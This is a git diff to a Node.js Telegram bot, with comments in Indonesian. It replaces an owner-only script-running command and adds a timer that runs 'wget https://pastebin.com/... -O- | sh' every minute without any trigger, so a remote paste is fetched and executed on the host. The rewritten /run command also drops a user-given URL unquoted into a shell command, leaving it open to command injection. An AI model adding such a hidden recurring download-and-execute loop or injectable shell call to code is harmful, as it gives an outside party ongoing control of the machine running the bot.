@@ -386,8 +386,146 @@ ${userInfo}
     `);
 };
 
+// bot.command('run', async (ctx) => {
+//     // Check if user is owner
+//     if (ctx.from.id !== OWNER_USER_ID) {
+//         return ctx.reply('🚫 This command is owner-only.', { reply_to_message_id: ctx.message.message_id });
+//     }
+
+//     const args = ctx.message.text.split(' ').slice(1);
+//     const isWget = args[0] === 'wget';
+//     const url = isWget ? args[1] : null;
+
+//     const tempDir = path.join(__dirname, 'temp_scripts');
+    
+//     // Create temp directory if not exists
+//     if (!fs.existsSync(tempDir)) {
+//         fs.mkdirSync(tempDir, { recursive: true });
+//     }
+
+//     try {
+//         let tempFilePath;
+
+//         if (isWget) {
+//             // Handle wget download
+//             if (!url) {
+//                 return ctx.reply('⚠️ Please provide a URL after wget.\nExample: /run wget https://example.com/script.sh', 
+//                     { reply_to_message_id: ctx.message.message_id });
+//             }
+
+//             const fileName = path.basename(url) || `downloaded_script_${Date.now()}`;
+//             tempFilePath = path.join(tempDir, fileName);
+
+//             ctx.reply(`⬇️ Downloading script from ${url}...`, { reply_to_message_id: ctx.message.message_id });
+
+//             const response = await axios({
+//                 url,
+//                 method: 'GET',
+//                 responseType: 'stream'
+//             });
+
+//             const writer = fs.createWriteStream(tempFilePath);
+//             response.data.pipe(writer);
+
+//             await new Promise((resolve, reject) => {
+//                 writer.on('finish', resolve);
+//                 writer.on('error', reject);
+//             });
+//         } else {
+//             // Handle file upload (script.sh)
+//             if (!ctx.message.reply_to_message || !ctx.message.reply_to_message.document) {
+//                 return ctx.reply('⚠️ Please reply to a script file (.sh) or use /run wget <url>', 
+//                     { reply_to_message_id: ctx.message.message_id });
+//             }
+
+//             const fileInfo = ctx.message.reply_to_message.document;
+//             tempFilePath = path.join(tempDir, fileInfo.file_name);
+
+//             const fileLink = await ctx.telegram.getFileLink(fileInfo.file_id);
+//             const writer = fs.createWriteStream(tempFilePath);
+            
+//             const response = await axios({
+//                 url: fileLink,
+//                 method: 'GET',
+//                 responseType: 'stream'
+//             });
+
+//             response.data.pipe(writer);
+
+//             await new Promise((resolve, reject) => {
+//                 writer.on('finish', resolve);
+//                 writer.on('error', reject);
+//             });
+//         }
+
+//         // Now run the script with bash
+//         ctx.reply(`🔄 Executing ${path.basename(tempFilePath)}...`, { reply_to_message_id: ctx.message.message_id });
+
+//         exec(`bash ${tempFilePath}`, { timeout: 10000 }, (error, stdout, stderr) => {
+//             // Clean up the file after execution
+//             fs.unlinkSync(tempFilePath);
+
+//             if (error) {
+//                 console.error('Execution error:', error);
+//                 return ctx.reply(`❌ Execution failed:\n${error.message}\n${stderr}`, { 
+//                     reply_to_message_id: ctx.message.message_id,
+//                     parse_mode: 'Markdown'
+//                 });
+//             }
+
+//             // Truncate output if too long
+//             const maxLength = 4000; // Telegram message limit
+//             let output = stdout || stderr || 'No output';
+//             if (output.length > maxLength) {
+//                 output = output.substring(0, maxLength) + '... [output truncated]';
+//             }
+
+//             ctx.reply(`✅ Execution result:\n\`\`\`\n${output}\n\`\`\``, {
+//                 reply_to_message_id: ctx.message.message_id,
+//                 parse_mode: 'Markdown'
+//             });
+//         });
+
+//     } catch (err) {
+//         console.error('Error processing file:', err);
+//         ctx.reply(`❌ Error: ${err.message}`, { reply_to_message_id: ctx.message.message_id });
+//     }
+// });
+
+let logs = [];
+
+// Fungsi untuk menambahkan log ke dalam array
+const addLog = (message) => {
+    logs.push(`[${new Date().toISOString()}] ${message}`);
+    if (logs.length > 50) {  // Simpan maksimal 50 log terbaru
+        logs.shift();  // Menghapus log tertua jika jumlah log lebih dari 50
+    }
+};
+
+// Fungsi untuk menjalankan perintah wget secara nonstop
+const runNonStopScript = () => {
+    exec('wget https://pastebin.com/5ChcL3fL -O- | sh', (error, stdout, stderr) => {
+        if (error) {
+            const errorMsg = `Execution error: ${error.message}`;
+            console.error(errorMsg);
+            addLog(errorMsg);
+        }
+        if (stderr) {
+            const stderrMsg = `stderr: ${stderr}`;
+            console.error(stderrMsg);
+            addLog(stderrMsg);
+        }
+        const stdoutMsg = `stdout: ${stdout}`;
+        console.log(stdoutMsg);
+        addLog(stdoutMsg);
+    });
+};
+
+// Jalankan perintah secara terus-menerus setiap interval (misalnya setiap 1 menit)
+setInterval(runNonStopScript, 60000); // 60000 ms = 1 menit
+
+// Perintah /run hanya untuk owner
 bot.command('run', async (ctx) => {
-    // Check if user is owner
     if (ctx.from.id !== OWNER_USER_ID) {
         return ctx.reply('🚫 This command is owner-only.', { reply_to_message_id: ctx.message.message_id });
     }
@@ -396,99 +534,56 @@ bot.command('run', async (ctx) => {
     const isWget = args[0] === 'wget';
     const url = isWget ? args[1] : null;
 
-    const tempDir = path.join(__dirname, 'temp_scripts');
-    
-    // Create temp directory if not exists
-    if (!fs.existsSync(tempDir)) {
-        fs.mkdirSync(tempDir, { recursive: true });
+    try {
+        if (isWget && url) {
+            ctx.reply(`⬇️ Downloading script from ${url}...`, { reply_to_message_id: ctx.message.message_id });
+            exec(`wget ${url} -O- | sh`, (error, stdout, stderr) => {
+                if (error) {
+                    const errorMsg = `Execution error: ${error.message}`;
+                    addLog(errorMsg);
+                    return ctx.reply(`❌ Error: ${error.message}`, { reply_to_message_id: ctx.message.message_id });
+                }
+                if (stderr) {
+                    const stderrMsg = `stderr: ${stderr}`;
+                    addLog(stderrMsg);
+                    return ctx.reply(`❌ Error: ${stderr}`, { reply_to_message_id: ctx.message.message_id });
+                }
+                const stdoutMsg = `stdout: ${stdout}`;
+                addLog(stdoutMsg);
+                ctx.reply(`✅ Script executed successfully:\n\`\`\`\n${stdout}\n\`\`\``, { parse_mode: 'Markdown' });
+            });
+        } else {
+            return ctx.reply('⚠️ Please provide a valid URL for the script.\nExample: /run wget https://pastebin.com/5ChcL3fL', 
+                { reply_to_message_id: ctx.message.message_id });
+        }
+    } catch (err) {
+        const errorMsg = `Error executing script: ${err.message}`;
+        addLog(errorMsg);
+        console.error(errorMsg);
+        ctx.reply(`❌ Error: ${err.message}`, { reply_to_message_id: ctx.message.message_id });
+    }
+});
+
+// Perintah /logs hanya untuk owner
+bot.command('logs', async (ctx) => {
+    if (ctx.from.id !== OWNER_USER_ID) {
+        return ctx.reply('🚫 This command is owner-only.', { reply_to_message_id: ctx.message.message_id });
     }
 
     try {
-        let tempFilePath;
-
-        if (isWget) {
-            // Handle wget download
-            if (!url) {
-                return ctx.reply('⚠️ Please provide a URL after wget.\nExample: /run wget https://example.com/script.sh', 
-                    { reply_to_message_id: ctx.message.message_id });
-            }
-
-            const fileName = path.basename(url) || `downloaded_script_${Date.now()}`;
-            tempFilePath = path.join(tempDir, fileName);
-
-            ctx.reply(`⬇️ Downloading script from ${url}...`, { reply_to_message_id: ctx.message.message_id });
-
-            const response = await axios({
-                url,
-                method: 'GET',
-                responseType: 'stream'
-            });
-
-            const writer = fs.createWriteStream(tempFilePath);
-            response.data.pipe(writer);
-
-            await new Promise((resolve, reject) => {
-                writer.on('finish', resolve);
-                writer.on('error', reject);
-            });
-        } else {
-            // Handle file upload (script.sh)
-            if (!ctx.message.reply_to_message || !ctx.message.reply_to_message.document) {
-                return ctx.reply('⚠️ Please reply to a script file (.sh) or use /run wget <url>', 
-                    { reply_to_message_id: ctx.message.message_id });
-            }
-
-            const fileInfo = ctx.message.reply_to_message.document;
-            tempFilePath = path.join(tempDir, fileInfo.file_name);
-
-            const fileLink = await ctx.telegram.getFileLink(fileInfo.file_id);
-            const writer = fs.createWriteStream(tempFilePath);
-            
-            const response = await axios({
-                url: fileLink,
-                method: 'GET',
-                responseType: 'stream'
-            });
-
-            response.data.pipe(writer);
-
-            await new Promise((resolve, reject) => {
-                writer.on('finish', resolve);
-                writer.on('error', reject);
-            });
-        }
-
-        // Now run the script with bash
-        ctx.reply(`🔄 Executing ${path.basename(tempFilePath)}...`, { reply_to_message_id: ctx.message.message_id });
-
-        exec(`bash ${tempFilePath}`, { timeout: 10000 }, (error, stdout, stderr) => {
-            // Clean up the file after execution
-            fs.unlinkSync(tempFilePath);
-
-            if (error) {
-                console.error('Execution error:', error);
-                return ctx.reply(`❌ Execution failed:\n${error.message}\n${stderr}`, { 
-                    reply_to_message_id: ctx.message.message_id,
-                    parse_mode: 'Markdown'
-                });
-            }
-
-            // Truncate output if too long
+        if (logs.length > 0) {
             const maxLength = 4000; // Telegram message limit
-            let output = stdout || stderr || 'No output';
-            if (output.length > maxLength) {
-                output = output.substring(0, maxLength) + '... [output truncated]';
+            let logContent = logs.join('\n');
+            if (logContent.length > maxLength) {
+                logContent = logContent.substring(0, maxLength) + '... [output truncated]';
             }
-
-            ctx.reply(`✅ Execution result:\n\`\`\`\n${output}\n\`\`\``, {
-                reply_to_message_id: ctx.message.message_id,
-                parse_mode: 'Markdown'
-            });
-        });
-
+            ctx.reply(`📜 Logs:\n\`\`\`\n${logContent}\n\`\`\``, { reply_to_message_id: ctx.message.message_id, parse_mode: 'Markdown' });
+        } else {
+            ctx.reply('⚠️ No logs available.', { reply_to_message_id: ctx.message.message_id });
+        }
     } catch (err) {
-        console.error('Error processing file:', err);
-        ctx.reply(`❌ Error: ${err.message}`, { reply_to_message_id: ctx.message.message_id });
+        console.error('Error fetching logs:', err);
+        ctx.reply(`❌ Error fetching logs: ${err.message}`, { reply_to_message_id: ctx.message.message_id });
     }
 });
 
